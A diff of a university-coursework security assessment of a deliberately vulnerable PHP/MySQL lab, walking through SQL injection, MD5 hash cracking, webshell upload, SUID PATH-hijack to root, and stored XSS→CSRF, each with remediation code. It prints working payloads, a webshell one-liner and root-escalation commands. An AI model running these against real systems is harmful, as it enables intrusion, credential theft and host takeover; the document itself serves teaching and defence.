@@ -1,381 +1,230 @@
-# Security Assessment Report — VulnShop Lab
+# Security Assessment Report — Chapter & Verse (Vulnerable Lab)
 
 **Scope:** a purpose-built, intentionally vulnerable PHP/MySQL application
-(`docker-compose` lab) demonstrating three independent attack chains.
+(`docker-compose` lab) demonstrating **one continuous attack chain** that takes an
+unauthenticated outsider all the way to **root** on the host.
 **Environment:** `php:8.2-apache` + `mysql:8.0`, app at `http://localhost:8088`.
 **Audience:** university cybersecurity coursework.
 
-> Every proof-of-concept in this report was executed against the running lab;
-> the quoted outputs are real. The application is insecure **by design** — do
-> not deploy it anywhere reachable by others.
+> Every proof-of-concept below was executed against the running lab; quoted outputs
+> are real. The application is insecure **by design** — do not deploy it anywhere
+> reachable by others.
 
-## Summary
+## Summary — the chain
 
-| # | Chain | Entry vulnerability | Worst outcome |
-|---|-------|--------------------|---------------|
-| 1 | SQLi → Webshell → Root | SQL injection (`CWE-89`) | Full DB disclosure + **root** on the host |
-| 2 | Stored XSS → CSRF | Stored XSS (`CWE-79`) + missing CSRF token (`CWE-352`) | Admin account takeover |
-| 3 | Upload → RCE → Root | Unrestricted file upload (`CWE-434`) | RCE + **root** on the host |
+| Step | Vulnerability | CWE | Result |
+|------|---------------|-----|--------|
+| 1 | SQL injection (UNION) in catalogue search | CWE-89 | Leak admin’s MD5 password hash |
+| 2 | Weak password storage (unsalted MD5) + weak password | CWE-916 / CWE-521 | Crack the hash → `trustno1` |
+| 3 | Unrestricted file upload behind admin login | CWE-434 | Admin login → webshell → RCE as `www-data` |
+| 4 | SUID binary with unsanitised `PATH` | CWE-426 / CWE-250 | Local privilege escalation → **root** |
 
-A common **local privilege-escalation** flaw (`CWE-250`/`CWE-426`, a SUID
-binary with an unsanitised `PATH`) turns every web-level compromise into root.
+Each step **depends on the previous one**: no hash without the SQLi, no admin login
+without the crack, no upload without the admin session, no root without the shell.
+
+A separate, non-chain issue (stored XSS → CSRF) is recorded at the end as an
+**Additional Finding**.
 
 ---
 
-## Attack 1 — SQL Injection → Webshell → Privilege Escalation
+# The Attack Chain
 
-### Vulnerability
-`app/vuln-sqli/login.php` and `app/vuln-sqli/search.php` build SQL by string
-concatenation of untrusted input:
+## Vulnerability (chain overview)
+A single application combines four independent weaknesses that compose into a full
+compromise: user input is concatenated into SQL; passwords are stored as unsalted
+MD5; an upload feature performs no content validation; and a SUID-root helper trusts
+`$PATH`. Individually each is serious; chained, they turn an anonymous HTTP client
+into `root`.
 
+## Impact (chain overview)
+Complete compromise of both the **application** (full admin account takeover and data
+disclosure) and the **host** (arbitrary command execution as root). An attacker could
+read or alter all data, backdoor the site, pivot to other services on the machine, or
+destroy it.
+
+---
+
+## Step 1 — SQL Injection → leak the admin hash
+
+**Vulnerability.** `app/vuln-sqli/search.php` builds its query by string
+concatenation:
 ```php
-// login.php — username concatenated directly
-$query = "SELECT id, username, role FROM users WHERE username='$u' AND password='$p'";
-
-// search.php — search term concatenated directly
 $query = "SELECT id, title, price FROM books WHERE title LIKE '%$q%'";
 ```
+Attacker-controlled `$q` becomes part of the SQL, enabling UNION-based extraction.
 
-Compounding issues:
-- The application DB account (`appuser`) was granted the **global `FILE`
-  privilege**, and `secure_file_priv` points at a directory **mounted under
-  the web docroot** — enabling `SELECT ... INTO OUTFILE` to write an
-  executable webshell.
-- Passwords are stored as **unsalted MD5**.
-- SQL errors are echoed to the page.
-
-### Impact
-- **Authentication bypass** (log in as any user without a password).
-- **Full database disclosure** via UNION injection (all usernames + hashes).
-- **Remote code execution** as `www-data` by writing a PHP webshell to disk.
-- **Root** on the container by chaining the webshell into the SUID privesc.
-
-### Proof of Concept
+**Proof of concept.**
 ```text
-# 1. Auth bypass — Username field:
-admin'-- -
-   => "Login OK — welcome admin (role: admin)"
+search box / q =
+  zzz' UNION SELECT id,CONCAT(username,0x3a,password),role FROM users WHERE username='admin'-- -
 
-# 2. Writable dir:
-zzz' UNION SELECT 1,@@secure_file_priv,3-- -
-   => /var/www/html/vuln-sqli/dump/
-
-# 3. Credential dump:
-zzz' UNION SELECT id,CONCAT(username,0x3a,password),role FROM users-- -
-   => admin:095dc5fefafb9cf5dec57ac7073b4cf7   (MD5 "S3cureAdmin!")
-   => alice:482c811da5d5b4bc6d497ffa98491e38   (MD5 "password123")
-
-# 4. Webshell drop:
-zzz' UNION SELECT '<?php system($_GET[0]); ?>','','' INTO OUTFILE '/var/www/html/vuln-sqli/dump/shell.php'-- -
-
-# 5. RCE:  GET /vuln-sqli/dump/shell.php?0=id   =>  uid=33(www-data) ...
-
-# 6. Root (through the webshell):
-cd /tmp && printf '#!/bin/sh\ncp /bin/bash /tmp/rootbash\nchmod 4755 /tmp/rootbash\n' > tar \
-  && chmod +x tar && PATH=/tmp:$PATH /usr/local/bin/backup-helper && /tmp/rootbash -p -c id
-   => uid=33(www-data) ... euid=0(root)
+=> admin:5fcfd41e547a12215b173ff47fdd3739
 ```
 
-### Remediation
-
-**1. Use prepared statements / parameterised queries — never concatenate.**
-
+**Remediation — parameterised queries (keep data out of the command):**
 ```php
-// login.php (fixed)
-$stmt = $mysqli->prepare(
-    'SELECT id, username, role, password FROM users WHERE username = ?'
-);
-$stmt->bind_param('s', $_POST['username']);
-$stmt->execute();
-$row = $stmt->get_result()->fetch_assoc();
-
-// Verify against a strong, salted hash (see #2), constant-time by design:
-if ($row && password_verify($_POST['password'], $row['password'])) {
-    session_regenerate_id(true);
-    $_SESSION['user_id'] = $row['id'];
-    $_SESSION['role']    = $row['role'];
-} else {
-    $error = 'Invalid credentials.';   // generic; no SQL errors leaked
-}
-```
-
-```php
-// search.php (fixed) — bind the LIKE term, escape wildcards
 $term = '%' . addcslashes($_GET['q'] ?? '', '%_\\') . '%';
 $stmt = $mysqli->prepare('SELECT id, title, price FROM books WHERE title LIKE ?');
 $stmt->bind_param('s', $term);
 $stmt->execute();
 $res = $stmt->get_result();
 ```
+Also apply least privilege to the DB account (no `FILE`, only CRUD on `appdb`) and
+disable verbose error output in production.
 
-**2. Store passwords with a slow, salted hash.**
+---
 
+## Step 2 — Offline cracking of the weak hash
+
+**Vulnerability.** Passwords are stored as **unsalted MD5** (`CWE-916`), and the admin
+chose a password present in `rockyou.txt` (`CWE-521`). Unsalted MD5 is billions of
+guesses/second, and dictionary words fall immediately.
+
+**Proof of concept.**
+```bash
+echo 5fcfd41e547a12215b173ff47fdd3739 > hash.txt
+hashcat -m 0 -a 0 hash.txt rockyou.txt      # mode 0 = raw MD5
+hashcat -m 0 --show hash.txt
+```
+```text
+Status......: Cracked
+5fcfd41e547a12215b173ff47fdd3739:trustno1      # rockyou line #1001
+```
+(John the Ripper equivalent: `john --format=raw-md5 --wordlist=rockyou.txt hash.txt`.)
+
+**Remediation — strong, salted, slow hashing + a password policy:**
 ```php
-// at registration / password change
+// store
 $hash = password_hash($plaintext, PASSWORD_DEFAULT);   // bcrypt/argon2, per-user salt
-// login verification: password_verify($plaintext, $hash)
+// verify
+if (password_verify($plaintext, $row['password'])) { /* ok */ }
 ```
+Enforce length/complexity and screen new passwords against known-breached lists so a
+leaked hash is not trivially reversible.
 
-**3. Least privilege for the DB account — remove `FILE`, restrict file I/O.**
+---
 
-```sql
-REVOKE FILE ON *.* FROM 'appuser'@'%';
-GRANT SELECT, INSERT, UPDATE, DELETE ON appdb.* TO 'appuser'@'%';
-```
-```ini
-# my.cnf — forbid file writes entirely
-secure_file_priv = NULL
-```
-Never mount a DB-writable directory inside the web docroot.
+## Step 3 — Admin login → unrestricted upload → RCE
 
-**4. Don't leak errors in production.**
-
-```ini
-display_errors = Off
-log_errors = On
-```
-
-**5. Fix the privilege-escalation vector (shared by Attacks 1 & 3):**
-
-- Remove the SUID bit, or if a privileged helper is truly required, call
-  external programs by **absolute path**, scrub the environment, and drop
-  privileges:
-
-```c
-/* backup-helper (fixed) */
-#include <stdlib.h>
-#include <unistd.h>
-int main(void) {
-    /* no setuid(0); run as the invoking user */
-    char *env[] = { "PATH=/usr/bin:/bin", NULL };
-    execle("/bin/tar", "tar", "-czf", "/var/backups/webroot.tar.gz",
-           "-C", "/var/www", "html", (char*)NULL, env);   /* absolute path, clean env */
-    return 1;
+**Vulnerability.** The upload is correctly **gated to admins**:
+```php
+// app/vuln-upload/upload.php (access gate — runs before any output)
+if (empty($_SESSION['user_id']) || ($_SESSION['role'] ?? '') !== 'admin') {
+    header('Location: /login.php'); exit;
 }
+```
+…but once an admin session exists, the upload itself does **no validation**:
+```php
+$name = basename($_FILES['file']['name']);   // trusts the client filename
+move_uploaded_file($_FILES['file']['tmp_name'], $UP_DIR . '/' . $name);  // no checks
+```
+The folder is web-accessible and executes PHP. The gate restricts *who* can upload; it
+does nothing about *what* can be uploaded — and the cracked admin password satisfies
+the gate.
+
+**Proof of concept.**
+```text
+# the gate works: non-admins are blocked
+anon  -> 302 /login.php
+alice -> 302 /login.php                 (logged-in regular user)
+
+# cracked creds satisfy the gate
+login admin/trustno1 -> 302 /index.php
+GET /vuln-upload/upload.php (as admin) -> 200  ("Store media" form)
+
+# upload a webshell, then run commands
+shell.php = <?php system($_GET["cmd"]); ?>
+GET /vuln-upload/uploads/shell.php?cmd=id
+  => uid=33(www-data) gid=33(www-data) groups=33(www-data),999(sqlshare)
+```
+
+**Remediation — validate by content, not by name; make uploads non-executable:**
+```php
+$allowed = ['image/jpeg'=>'jpg','image/png'=>'png'];
+$mime = (new finfo(FILEINFO_MIME_TYPE))->file($_FILES['file']['tmp_name']);
+if (!isset($allowed[$mime])) { http_response_code(415); exit('File type not allowed.'); }
+// re-encode images to strip embedded payloads; never reuse the client name/extension
+$dest = $UP_DIR . '/' . bin2hex(random_bytes(16)) . '.' . $allowed[$mime];
+imagejpeg(imagecreatefromstring(file_get_contents($_FILES['file']['tmp_name'])), $dest);
+```
+Store uploads outside the web root (or disable execution there, e.g. an `uploads/`
+`.htaccess` with `php_admin_flag engine off` + `SetHandler none`). Keep the admin gate —
+it is good defence-in-depth, just not a substitute for upload validation.
+
+---
+
+## Step 4 — Local privilege escalation to root
+
+**Vulnerability.** `/usr/local/bin/backup-helper` is SUID-root and calls `tar` by a
+relative name, trusting the inherited `$PATH` (`CWE-426` untrusted search path).
+
+**Proof of concept** (run through the webshell from Step 3):
+```bash
+cd /tmp && printf '#!/bin/sh\ncp /bin/bash /tmp/rootbash\nchmod 4755 /tmp/rootbash\n' > tar \
+  && chmod +x tar && PATH=/tmp:$PATH /usr/local/bin/backup-helper && /tmp/rootbash -p -c 'id; cat /root/flag.txt'
+```
+```text
+uid=33(www-data) gid=33(www-data) euid=0(root) groups=33(www-data),999(sqlshare)
+FLAG{root_access_achieved_in_lab}
+```
+
+**Remediation — remove the SUID path-trust, and contain the blast radius:**
+```c
+/* call external tools by absolute path with a scrubbed environment; drop privilege */
+char *env[] = { "PATH=/usr/bin:/bin", NULL };
+execle("/bin/tar", "tar", "-czf", "/var/backups/webroot.tar.gz",
+       "-C", "/var/www", "html", (char*)NULL, env);
 ```
 ```bash
-chmod u-s /usr/local/bin/backup-helper      # drop SUID
+chmod u-s /usr/local/bin/backup-helper      # drop SUID if the helper isn't essential
 ```
-- Run the web server as an unprivileged user and run the container with
-  `no-new-privileges` and a read-only root filesystem:
-
 ```yaml
-# docker-compose.yml (hardened web service)
+# docker-compose.yml — stop a web-level RCE from becoming root
 web:
   security_opt: ["no-new-privileges:true"]
+  cap_drop: ["ALL"]
   read_only: true
   tmpfs: ["/tmp"]
-  cap_drop: ["ALL"]
 ```
 
 ---
 
-## Attack 2 — Stored XSS → CSRF (Account Takeover)
+## Consolidated remediation checklist (chain)
 
-### Vulnerability
-`app/vuln-xss-csrf/comment.php` stores the comment body and later renders it
-**without output encoding and with no Content-Security-Policy**:
+- [ ] Parameterised queries everywhere; least-privilege DB account; no verbose errors.
+- [ ] `password_hash()` / `password_verify()` (bcrypt/argon2); password policy + breach screening.
+- [ ] Uploads: content-type allow-list, re-encode, random name, **non-executable** directory (ideally outside the web root). Keep the admin gate as defence-in-depth.
+- [ ] No SUID binaries that call programs via `$PATH`; absolute paths + clean environment; drop the SUID bit where possible.
+- [ ] Container hardening: `no-new-privileges`, `cap_drop: ALL`, read-only FS, unprivileged runtime user — so a single web bug cannot reach root.
 
-```php
-echo $row['body'];     // raw HTML/JS sink -> stored XSS
-```
+---
 
-`app/vuln-xss-csrf/change_email.php` performs a state change on `POST` using
-only the ambient session, with **no anti-CSRF token**, no origin check, and no
-`SameSite` restriction on the session cookie:
+# Additional Finding (not part of the chain): Stored XSS → CSRF
 
-```php
-if ($_SERVER['REQUEST_METHOD'] === 'POST') {
-    // no token check at all
-    $stmt = mysqli_prepare($mysqli, 'UPDATE users SET email=? WHERE id=?');
-    ...
-}
-```
+**Vulnerability.** `app/vuln-xss-csrf/comment.php` echoes review text with no output
+encoding and no CSP (`echo $row['body'];`), and `app/vuln-xss-csrf/change_email.php`
+changes the account email on POST with **no anti-CSRF token**. A stored review can run
+script in any viewer’s session — including an admin’s — and silently change their email.
 
-### Impact
-Any visitor's comment runs JavaScript in every other viewer's session,
-including the admin's. Chained with the tokenless email-change endpoint, an
-attacker silently changes the **admin's** email — the first move in a full
-account takeover (password-reset emails then flow to the attacker).
+**Impact.** Account takeover of any user who views a malicious review (changing the
+email is the first move; password-reset links then flow to the attacker). This is a
+powerful bug, but it is a **separate path** from the root chain above.
 
-### Proof of Concept
-Stored comment:
-```html
-<script>fetch("/vuln-xss-csrf/change_email.php",{method:"POST",
- headers:{"Content-Type":"application/x-www-form-urlencoded"},
- credentials:"include",body:"email=attacker@evil.test"});</script>
-```
-Verified in a real headless browser — the admin only logged in and opened the
-comments page:
+**Proof of concept.**
 ```text
-POST .../change_email.php -> 200   body: email=browser-xss-csrf@evil.test
-DB:  admin  admin@lab.local   ->   admin  browser-xss-csrf@evil.test
+store review: <script>fetch('/vuln-xss-csrf/change_email.php',{method:'POST',
+  headers:{'Content-Type':'application/x-www-form-urlencoded'},
+  credentials:'include',body:'email=attacker@evil.test'})</script>
+=> served back verbatim; when the victim views the page their email changes to the attacker's.
 ```
 
-### Remediation
-
-**1. Output-encode on render (stops the XSS).**
-
+**Remediation.**
 ```php
-// comment.php (fixed)
-echo htmlspecialchars($row['body'], ENT_QUOTES | ENT_HTML5, 'UTF-8');
+echo htmlspecialchars($row['body'], ENT_QUOTES | ENT_HTML5, 'UTF-8');   // encode output
+header("Content-Security-Policy: default-src 'self'; script-src 'self'; object-src 'none'");
+// require a per-session CSRF token on every state change:
+if (!hash_equals($_SESSION['csrf'] ?? '', $_POST['csrf'] ?? '')) { http_response_code(403); exit; }
+// and harden the session cookie: HttpOnly + SameSite=Strict + Secure
 ```
-
-**2. Add a Content-Security-Policy as defence-in-depth** (blocks inline JS even
-if an encoding is ever missed):
-
-```php
-// top of every page / in a front controller
-header("Content-Security-Policy: default-src 'self'; script-src 'self'; object-src 'none'; base-uri 'none'");
-header('X-Content-Type-Options: nosniff');
-```
-
-**3. Require a per-session CSRF token on all state-changing requests.**
-
-```php
-// issue a token (once per session)
-if (empty($_SESSION['csrf'])) {
-    $_SESSION['csrf'] = bin2hex(random_bytes(32));
-}
-
-// in the form
-echo '<input type="hidden" name="csrf" value="'
-   . htmlspecialchars($_SESSION['csrf'], ENT_QUOTES) . '">';
-
-// change_email.php (fixed) — verify before acting
-if ($_SERVER['REQUEST_METHOD'] === 'POST') {
-    if (!hash_equals($_SESSION['csrf'] ?? '', $_POST['csrf'] ?? '')) {
-        http_response_code(403);
-        exit('CSRF validation failed');
-    }
-    $stmt = $mysqli->prepare('UPDATE users SET email=? WHERE id=?');
-    $stmt->bind_param('si', $_POST['email'], $_SESSION['user_id']);
-    $stmt->execute();
-}
-```
-
-**4. Harden the session cookie** (so cross-site requests can't carry it and
-script can't read it):
-
-```php
-session_set_cookie_params([
-    'httponly' => true,     // JS cannot read the cookie
-    'samesite' => 'Strict', // not sent on cross-site requests
-    'secure'   => true,     // HTTPS only
-]);
-session_start();
-```
-
-> Note: XSS and CSRF must **both** be fixed. A CSRF token alone is useless if an
-> attacker has XSS, because injected script running in the page can simply read
-> the token. Encoding output + CSP removes that capability; the token then
-> stops classic cross-origin CSRF.
-
----
-
-## Attack 3 — Unrestricted File Upload → RCE → Root
-
-### Vulnerability
-`app/vuln-upload/upload.php` trusts the client filename and performs **no
-validation** before saving into a PHP-executing directory:
-
-```php
-$name = basename($_FILES['file']['name']);     // only strips path
-$dest = $UP_DIR . '/' . $name;                 // ./uploads/<name>
-move_uploaded_file($_FILES['file']['tmp_name'], $dest);   // no checks at all
-```
-
-No extension allow-list, no MIME/content inspection, no re-encoding, and the
-`uploads/` directory is under the docroot with PHP execution enabled.
-
-### Impact
-Any visitor uploads `evil.php` and requests it, gaining **remote code
-execution** as `www-data`, then **root** via the shared SUID privesc.
-
-### Proof of Concept
-```php
-<?php system($_GET["cmd"]); ?>
-```
-```text
-POST /vuln-upload/upload.php  (file=evil.php)        => Uploaded: evil.php
-GET  /vuln-upload/uploads/evil.php?cmd=id            => uid=33(www-data) ...
-... PATH-hijack backup-helper through the shell      => euid=0(root)
-GET  .../evil.php?cmd=cat /root/flag.txt             => FLAG{root_access_achieved_in_lab}
-```
-
-### Remediation
-
-**1. Validate by content, not by the client-supplied name; use an allow-list;
-re-generate the stored name and extension.**
-
-```php
-// upload.php (fixed)
-$allowed = [
-    'image/jpeg' => 'jpg',
-    'image/png'  => 'png',
-    'application/pdf' => 'pdf',
-];
-
-$tmp  = $_FILES['file']['tmp_name'];
-$mime = (new finfo(FILEINFO_MIME_TYPE))->file($tmp);   // detect real type
-if (!isset($allowed[$mime])) {
-    http_response_code(415);
-    exit('File type not allowed.');
-}
-
-// For images, re-encode to strip any embedded payload (defang polyglots):
-if (str_starts_with($mime, 'image/')) {
-    $img = imagecreatefromstring(file_get_contents($tmp));
-    if ($img === false) { http_response_code(422); exit('Invalid image.'); }
-}
-
-// Never reuse the client name/extension:
-$ext      = $allowed[$mime];
-$safeName = bin2hex(random_bytes(16)) . '.' . $ext;
-$dest     = $UP_DIR . '/' . $safeName;
-
-if (str_starts_with($mime, 'image/')) {
-    imagejpeg($img, $dest);                    // re-encoded, not the raw upload
-} else {
-    move_uploaded_file($tmp, $dest);
-}
-```
-
-**2. Make the upload directory non-executable** (defence-in-depth — even a
-`.php` that lands there cannot run):
-
-```apache
-# app/vuln-upload/uploads/.htaccess
-php_admin_flag engine off
-SetHandler none
-RemoveHandler .php .phtml .php3 .php4 .php5 .phar
-RemoveType .php .phtml
-Require all granted
-```
-Better still, store uploads **outside the docroot** and serve them through a
-script that sets `Content-Disposition: attachment` and a fixed `Content-Type`.
-
-**3. Enforce size limits and reject double extensions / null bytes** (the
-allow-list + random name above already neutralises `shell.php.jpg`,
-`shell.pHp`, `shell.php%00.jpg`, etc.).
-
-**4. Apply the same privilege-escalation fix as Attack 1** (drop the SUID bit,
-`no-new-privileges`, least-privilege container) so an upload-based RCE cannot
-reach root.
-
----
-
-## Consolidated remediation checklist
-
-- [ ] Parameterised queries everywhere; no string-built SQL.
-- [ ] `password_hash()` / `password_verify()` (bcrypt/argon2), never MD5.
-- [ ] DB account: drop `FILE`; `secure_file_priv = NULL`; grant only CRUD on `appdb`.
-- [ ] `display_errors = Off`, log server-side only.
-- [ ] Output-encode all user data (`htmlspecialchars`) + strict CSP + `nosniff`.
-- [ ] Per-session CSRF tokens (`hash_equals`) on every state change.
-- [ ] Session cookie `HttpOnly`, `SameSite=Strict`, `Secure`.
-- [ ] Uploads: content-type allow-list, re-encode, random name, non-executable
-      dir (ideally outside docroot), size limits.
-- [ ] No SUID binaries calling programs via `$PATH`; absolute paths + clean env.
-- [ ] Container hardening: `no-new-privileges`, `cap_drop: ALL`, read-only FS,
-      unprivileged runtime user.
+Both fixes are needed together: output encoding + CSP remove the XSS, and the CSRF
+token stops forged cross-origin state changes.
